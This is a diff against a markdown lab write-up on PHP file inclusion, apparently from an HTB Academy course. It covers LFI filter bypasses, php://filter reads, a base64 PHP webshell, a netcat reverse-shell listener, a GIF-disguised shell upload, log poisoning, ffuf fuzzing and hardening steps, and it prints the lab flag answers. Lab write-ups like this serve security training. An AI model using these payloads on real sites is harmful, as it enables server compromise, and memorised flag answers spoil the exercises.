@@ -75,9 +75,6 @@ There are 2 languages, lets select one of them arbitrary:
 *_Figure 1.3 — Lab execution and output verification (Page 1)_*
 
 
-
-### located – '/etc/passwd'. (full path wont work)
-
 The file name 'en.php' appears on the URL, undicating the website in retrieving
 the content in the English language from a file called 'en.php' located on the
 web server machine, we can assume the Spanish page retrieved in a similar
@@ -117,7 +114,6 @@ t
 *_Figure 3.1 — Lab execution and output verification (Page 3)_*
 
 
-
 ### Basic Bypasses
 
 > **Lab Question (Page 4)**: The above web application employs more than one filter to avoid LFI exploitation. Try to bypass these filters to read /flag.txt
@@ -140,7 +136,6 @@ languages/....//....//....//....//flag.txt
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/file-inclusion/p004_01.jpg)
 *_Figure 4.1 — Lab execution and output verification (Page 4)_*
-
 
 
 ### PHP Filters
@@ -173,9 +168,6 @@ matter, not just the 200 OK.
 *_Figure 5.2 — Lab execution and output verification (Page 5)_*
 
 
-
-### request
-
 Now lets try to access it on the browser, normal access will not work – there
 are defenses in place against this, so we will base-64 encode our URL path
 request:
@@ -191,7 +183,6 @@ Lets decode it:
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/file-inclusion/p006_02.png)
 *_Figure 6.2 — Lab execution and output verification (Page 6)_*
-
 
 
 ### PHP Wrappers
@@ -223,9 +214,6 @@ encode/resource=../../../../etc/php/7.4/apache2/php.ini
 *_Figure 7.2 — Lab execution and output verification (Page 7)_*
 
 
-
-### are going to do
-
 Here is the base64 encoded php configuration file, lets decode it:
 
 We can see in the decoded window – the beginning of the php configuration
@@ -246,9 +234,6 @@ are going to do:
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/file-inclusion/p008_02.png)
 *_Figure 8.2 — Lab execution and output verification (Page 8)_*
 
-
-
-### and run simple command to confirm it works
 
 ```bash
 echo '<?php system($_GET["cmd"]); ?>' | base64
@@ -282,9 +267,6 @@ It seems this weird '37809e2f8952f06139011994726d9ef1.txt' is our flag.
 *_Figure 9.3 — Lab execution and output verification (Page 9)_*
 
 
-
-### Lets cat it
-
 > **Lab Question (Page 10)**: Attack the target, gain command execution by exploiting the RFI vulnerability, and then look for the flag under one of the directories in /
 >
 > **Flag / Answer**: `99a8fc05f033f2fc0cf9a6f9826f83f4`
@@ -306,9 +288,6 @@ encode/resource=en.php
 *_Figure 10.1 — Lab execution and output verification (Page 10)_*
 
 
-
-### other security mechanism
-
 good. Its on. Lets proceed.
 *note – 'allow_url_include' is a requirement for remote file inclusion, but that
 it self is not guaranteed to always work in real world environment. *
@@ -325,18 +304,12 @@ other security mechanism:
 *_Figure 11.2 — Lab execution and output verification (Page 11)_*
 
 
-
-### where we created the shell.php
-
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/file-inclusion/p012_01.jpg)
 *_Figure 12.1 — Lab execution and output verification (Page 12)_*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/file-inclusion/p012_02.jpg)
 *_Figure 12.2 — Lab execution and output verification (Page 12)_*
 
-
-
-### directory, we will enter the following URL
 
 It works. Now we need to find the flag.
 
@@ -346,7 +319,6 @@ First lets set the listener on the pwnbox, we will listen on port 4444:
 ```bash
 nc -lnvp 4444
 ```
-
 
 
 Next, on the same directory where we set the normal shell.php, we will create
@@ -371,9 +343,6 @@ directory, we will enter the following URL:
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/file-inclusion/p013_02.jpg)
 *_Figure 13.2 — Lab execution and output verification (Page 13)_*
 
-
-
-### But on the netcat listener
 
 On the website itself we wont see anything of worth…
 
@@ -405,7 +374,6 @@ cat /exercise/flag.txt
 *_Figure 14.4 — Lab execution and output verification (Page 14)_*
 
 
-
 ### LFI and File Uploads
 
 > **Lab Question (Page 15)**: Use any of the techniques covered in this section to gain RCE and read the flag at /
@@ -417,7 +385,6 @@ cat /exercise/flag.txt
 
 for this section we are provided with the page '/settings.php':
 `http://<target-IP>:>target-port>/settings.php`
-
 
 
 Lets prepare our payload:
@@ -437,9 +404,6 @@ Now, lets upload our 'shell.gif' file (click the avatar image, then select 'shel
 *_Figure 15.2 — Lab execution and output verification (Page 15)_*
 
 
-
-### Then → upload
-
 #### Technical Methodology & Exploit Execution:
 
 `http://<target-IP>:<target-port>/index.php?language=./profile_images/shell.gif&cmd=id`
@@ -457,9 +421,6 @@ It works (ignore the 'GIF8' in the beginning).
 *_Figure 16.3 — Lab execution and output verification (Page 16)_*
 
 
-
-### Now lets locate the obtain the flag from '/' directory
-
 Now lets locate the obtain the flag from '/' directory:
 `http://<target-IP>:<target-port>/index.php?language=./profile_images/shell.gif&cmd=ls /`
 
@@ -473,7 +434,6 @@ The flag file is '2f40d853e2d4768d87da1c81772bae0a.txt'
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/file-inclusion/p017_02.jpg)
 *_Figure 17.2 — Lab execution and output verification (Page 17)_*
-
 
 
 ### Log Poisoning
@@ -508,9 +468,6 @@ value>
 *_Figure 18.2 — Lab execution and output verification (Page 18)_*
 
 
-
-### Lets try to set to Spanish
-
 And here it is, with selected language – English and other parameters.
 
 Lets try to set to Spanish:
@@ -525,7 +482,6 @@ So lets set 'language' – to php webshell:
 3F%3E
 
 
-
 It wont show anything interesting, but now, lets enter again our cookie file,
 with the cmd command 'pwd':
 
@@ -535,9 +491,6 @@ with the cmd command 'pwd':
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/file-inclusion/p019_02.jpg)
 *_Figure 19.2 — Lab execution and output verification (Page 19)_*
 
-
-
-### proxy interceptor off)
 
 > **Lab Question (Page 20)**: Try to use a different technique to gain RCE and read the flag at /
 >
@@ -560,9 +513,6 @@ proxy interceptor off):
 *_Figure 20.2 — Lab execution and output verification (Page 20)_*
 
 
-
-### page, this time with the interceptor on
-
 > **Lab Question (Page 21)**: (obtaining the pwd with cookie file manipulation). Anyway we can observe that those logs contain the remote IP address, request page, response code, and the User-Agent header. We can manipulate the User-Agent to gain code execution, lets refresh the page, this time with the interceptor on: The user-agent is in line 5, lets give it a little manipulation for testing:
 >
 > **Flag / Answer**: `Completed / Verified`
@@ -574,9 +524,6 @@ proxy interceptor off):
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/file-inclusion/p021_02.jpg)
 *_Figure 21.2 — Lab execution and output verification (Page 21)_*
 
-
-
-### Then – we forward the request, and observe the logs again
 
 Then – we forward the request, and observe the logs again:
 
@@ -607,9 +554,6 @@ should be able to execute commands on the 'access.log' page:
 *_Figure 23.2 — Lab execution and output verification (Page 23)_*
 
 
-
-### The file near the red arrow is our flag
-
 The file near the red arrow is our flag:
 `http://<target-IP>:<target-port>?language=/var/log/apache2/access.log&cmd=cat`
 /c85ee5082f4c723ace6c0796e3a3db09.txt
@@ -628,7 +572,6 @@ Like this:
 
 ![Figure 24.1 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/file-inclusion/p024_01.jpg)
 *_Figure 24.1 — Lab execution and output verification (Page 24)_*
-
 
 
 ### Automated Scanning
@@ -665,9 +608,6 @@ ffuf -w burp-parameter-names.txt:FUZZ -u 'http://<target-IP>:<target-port>/index
 *_Figure 25.3 — Lab execution and output verification (Page 25)_*
 
 
-
-### and such..)
-
 We can observe that there are a lot of results, and seemingly all of them has
 the same size (and words and lines). Lets try to filter out that size – 2309. We
 will also add '-s' to suppress any redundant output (progress bar, further info
@@ -697,9 +637,6 @@ ffuf -w LFI-Jhaddix.txt:FUZZ -u 'http://<target-IP>:<target-port>/index.php?view
 *_Figure 26.2 — Lab execution and output verification (Page 26)_*
 
 
-
-### exclude that as well in the same manner
-
 *
 *
 
@@ -724,9 +661,6 @@ Those parameters seem to work. lets test that on the browser:
 *_Figure 27.3 — Lab execution and output verification (Page 27)_*
 
 
-
-### Lets replace the '/etc/passwd' with '/flag.txt'
-
 We got a hit! that's the '/etc/passwd' content.
 Lets replace the '/etc/passwd' with '/flag.txt':
 `http://<target-IP>:<target-port>/index.php?view=../../../../../../../../../../../../../`
@@ -737,7 +671,6 @@ Lets replace the '/etc/passwd' with '/flag.txt':
 
 ![Figure 28.2 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/file-inclusion/p028_02.jpg)
 *_Figure 28.2 — Lab execution and output verification (Page 28)_*
-
 
 
 ### File Inclusion Prevention
@@ -777,9 +710,6 @@ As we are told for the apache file, that would be the second result.
 *_Figure 29.3 — Lab execution and output verification (Page 29)_*
 
 
-
-### found (sudo is required for the modification)
-
 > **Lab Question (Page 30)**: Edit the php.ini file to block system(), then try to execute PHP Code that uses system. Read the /var/log/apache2/error.log file and fill in the blank: system() has been disabled for ________ reasons.
 >
 > **Flag / Answer**: `security`
@@ -812,9 +742,6 @@ sudo nano restart apache2
 ![Figure 30.3 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/file-inclusion/p030_03.jpg)
 *_Figure 30.3 — Lab execution and output verification (Page 30)_*
 
-
-
-### in it – we will paste the following simple content
 
 Now when that's done -  lets create a dummy php file in '/var/www/html'
 (website home directory). We will call it 'test.php'.
@@ -852,7 +779,6 @@ The missing word is 'security'
 *_Figure 31.3 — Lab execution and output verification (Page 31)_*
 
 
-
 ### Capstone: Skills Assessment
 
 > **Lab Question (Page 32)**: Assess the web application and use a variety of techniques to gain remote code execution and find a flag in the / root directory of the file system. Submit the contents of the flag as your answer.
@@ -880,9 +806,6 @@ We can see the URL format is '/index.php?page=`<page>`', where in this case,
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/file-inclusion/p032_02.jpg)
 *_Figure 32.2 — Lab execution and output verification (Page 32)_*
 
-
-
-### 'Automated Scanning' section in detail
 
 Now, in this stage any directory traversal will fail (even with attempted bypass),
 neither automated one.
@@ -914,9 +837,6 @@ encode/resource=index
 *_Figure 33.2 — Lab execution and output verification (Page 33)_*
 
 
-
-### We can see the base64 encoded index page. Lets decode it
-
 We can see the base64 encoded index page. Lets decode it:
 
 We can see this extra line in the page source, which was not in the original
@@ -939,9 +859,6 @@ lets run here ffuff automated directory traversal to see where can we get.
 ![Figure 34.3 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/file-inclusion/p034_03.jpg)
 *_Figure 34.3 — Lab execution and output verification (Page 34)_*
 
-
-
-### file is 5. So lets enter the URL
 
 We will use the wordlist 'LFI-Jhaddix.txt'
 ```bash
@@ -975,9 +892,6 @@ same method to get to the server access.log file.
 *_Figure 35.3 — Lab execution and output verification (Page 35)_*
 
 
-
-### 'Web Developer Tools'
-
 For that, we need to determine which linux service is running the website.
 Luckily for us, the http response header – server property gives us the answer.
 Lets refresh the page, however we will set developer settings network tab on
@@ -1002,9 +916,6 @@ access.log
 ![Figure 36.3 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/file-inclusion/p036_03.png)
 *_Figure 36.3 — Lab execution and output verification (Page 36)_*
 
-
-
-### To run in the server 'ls /'
 
 We are in. we will proceed with the user-agent manipulation to obtain RCE
 technique used in the 'Log Poisoning' section.
